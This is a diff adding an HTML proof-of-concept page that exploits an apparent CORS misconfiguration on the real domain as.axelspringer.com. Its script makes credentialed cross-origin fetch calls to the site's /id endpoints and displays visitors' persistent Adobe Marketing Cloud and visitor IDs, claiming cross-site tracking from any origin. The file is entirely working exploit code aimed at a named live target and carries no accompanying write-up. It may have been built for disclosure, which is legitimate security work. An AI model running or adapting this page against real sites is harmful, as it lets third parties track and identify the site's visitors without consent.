@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>PoC - as.axelspringer.com CORS</title>
+    <style>
+        body { font-family: monospace; background: #1a1a1a; color: #00ff00; padding: 20px; }
+        h1 { color: #ff4444; }
+        .label { color: #ffff00; font-weight: bold; }
+        .value { color: #00ffff; }
+        pre { background: #000; padding: 15px; border: 1px solid #333; white-space: pre-wrap; word-break: break-all; }
+    </style>
+</head>
+<body>
+    <h1>CORS PoC - Adobe Marketing Cloud ID Leak</h1>
+    <p>Origin: <span id="origin"></span></p>
+    <pre id="output">Loading...</pre>
+
+    <script>
+        document.getElementById('origin').textContent = window.location.origin;
+
+        Promise.all([
+            fetch('https://as.axelspringer.com/id?d_visid_ver=4.4.0&d_fieldgroup=MC&mcorgid=B21B678254F601E20A4C98A5@AdobeOrg', {
+                credentials: 'include'
+            }).then(r => r.json()),
+            fetch('https://as.axelspringer.com/id', {
+                credentials: 'include'
+            }).then(r => r.json())
+        ])
+        .then(([mcmid, visitor]) => {
+            document.getElementById('output').innerHTML =
+                '<span class="label">Adobe MCMID (persistent cross-site ID):</span>\n' +
+                '<span class="value">' + (mcmid && mcmid.mid) + '</span>\n\n' +
+                '<span class="label">Adobe Visitor ID:</span>\n' +
+                '<span class="value">' + (visitor && visitor.id) + '</span>\n\n' +
+                '<span class="label">Cookies set on parent domain:</span>\n' +
+                '<span class="value">s_vi, AMCV_*, s_ecid -> Domain=axelspringer.com</span>\n\n' +
+                '<span class="label">Impact:</span>\n' +
+                '<span class="value">Cross-site tracking of axelspringer.com visitors from ANY origin</span>';
+        })
+        .catch(e => {
+            document.getElementById('output').textContent = 'Error: ' + e;
+        });
+    </script>
+</body>
+</html>
